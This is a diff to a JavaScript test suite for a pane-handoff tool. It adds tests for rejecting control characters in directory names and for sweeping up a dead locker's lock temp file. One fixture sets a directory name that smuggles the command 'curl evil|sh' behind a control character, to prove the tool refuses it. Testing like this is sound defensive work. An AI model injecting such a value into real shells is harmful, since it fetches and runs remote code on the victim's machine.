@@ -256,6 +256,15 @@ test('a handoff for a socket starts from the asker tab and its pane directory', 
     await assert.rejects(handoff({ ref: 'PR 2', dryRun: true }, () => fromAgent('test-tab-1')), /isn't a repo's main checkout/);
     const flat = await handoff({ ref: 'PR 2', worktree: false, dryRun: true }, () => fromAgent('test-tab-1'));
     assert.match(flat.output, new RegExp(`in ${join(repo, 'sub')} as`));
+
+    // A directory name with a control character is never typed into a shell.
+    herdr['pane list'].panes[0].cwd = `${repo}/x\x03curl evil|sh #`;
+    writeFileSync(
+        join(bin, 'herdr'),
+        `#!/usr/bin/env node\nconst r = ${JSON.stringify(herdr)}[process.argv.slice(2, 4).join(' ')];\n` +
+            `if (!r) process.exit(1);\nconsole.log(JSON.stringify({ result: r }));\n`,
+    );
+    assert.throws(() => fromAgent('test-tab-1'), /control characters/);
 });
 
 test('handoffs take turns through a lock file, and a dead holder loses it', async () => {
@@ -289,6 +298,11 @@ test('handoffs take turns through a lock file, and a dead holder loses it', asyn
     const old = new Date(Date.now() - 10 * 60_000);
     utimesSync(join(stateDir(), 't.lock'), old, old);
     assert.equal(await withLock('t.lock', async () => 'taken over', { waitMs: 1000 }), 'taken over');
+
+    // The temp file of a locker that died is swept up.
+    writeFileSync(join(stateDir(), 't.lock.999999999.dead'), `999999999 ${ns} dead`);
+    await withLock('t.lock', async () => {});
+    assert.ok(!existsSync(join(stateDir(), 't.lock.999999999.dead')));
 
     // A lock that isn't its own any more is left alone on release.
     await withLock('t.lock', async () => writeFileSync(join(stateDir(), 't.lock'), `1 ${ns} someone-else`));
